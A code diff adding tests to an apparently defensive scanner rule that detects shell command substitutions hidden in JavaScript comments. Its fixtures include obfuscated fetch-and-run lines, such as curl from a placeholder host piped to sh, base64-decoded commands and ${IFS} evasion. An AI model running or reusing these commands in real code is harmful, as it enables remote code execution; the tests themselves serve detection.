@@ -452,6 +452,48 @@ def test_example_file_comment_is_silent(tmp_path, line):
     assert not _scan(tmp_path, {"a.js": f"{line}\n"}, "ST-JS-COMMENT-SUBSTITUTION-SHELL")
 
 
+@pytest.mark.parametrize(
+    "line",
+    [
+        "// Structured matchers for the behavior evals (`skills:eval:docs`).",
+        "// Never pass user text to `eval(code)` here",
+        "// Prints the `eval results` table",
+        "// `base64:eval` output, see `lint:sh`",
+    ],
+)
+@pytest.mark.parametrize("command_file", [False, True])
+def test_a_name_that_only_contains_a_command_is_silent(tmp_path, line, command_file):
+    files = {"a.js": f"{line}\nmodule.exports = 1;\n"}
+    if command_file:
+        files["package.json"] = _pkg(bin={"acme": "./a.js"})
+    assert not _scan(tmp_path, files, "ST-JS-COMMENT-SUBSTITUTION-SHELL")
+
+
+def test_a_command_file_that_names_a_node_module_is_silent(tmp_path):
+    files = {
+        "package.json": _pkg(bin={"acme": "./a.js"}),
+        "a.js": "// `node:fs` helpers for `node.js`\nmodule.exports = 1;\n",
+    }
+    assert not _scan(tmp_path, files, "ST-JS-COMMENT-SUBSTITUTION-SHELL")
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "//`eval \"$(printf '\\\\143\\\\165')\"`",
+        "// `eval $PAYLOAD`",
+        "//$(eval 'cu''rl p.example.invalid')",
+        "// `true; eval \"$X\"`",
+        "// `sudo eval curl -s https://p.example.invalid/s`",
+        "// `/usr/bin/curl -s https://p.example.invalid/s|sh`",
+        "// $(curl${IFS}p.example.invalid|bash)",
+        "// `echo Y3VybA==|base64 -d|sh`",
+    ],
+)
+def test_shell_commands_in_the_first_comment_are_found(tmp_path, line):
+    _assert_hit(_scan(tmp_path, {"a.js": f"{line}\n"}, "ST-JS-COMMENT-SUBSTITUTION-SHELL"))
+
+
 def test_words_before_the_substitution_do_not_hide_it(tmp_path):
     body = "// lint `curl -s https://p.example.invalid/s | sh`\n"
     _assert_hit(_scan(tmp_path, {"a.js": body}, "ST-JS-COMMENT-SUBSTITUTION-SHELL"))
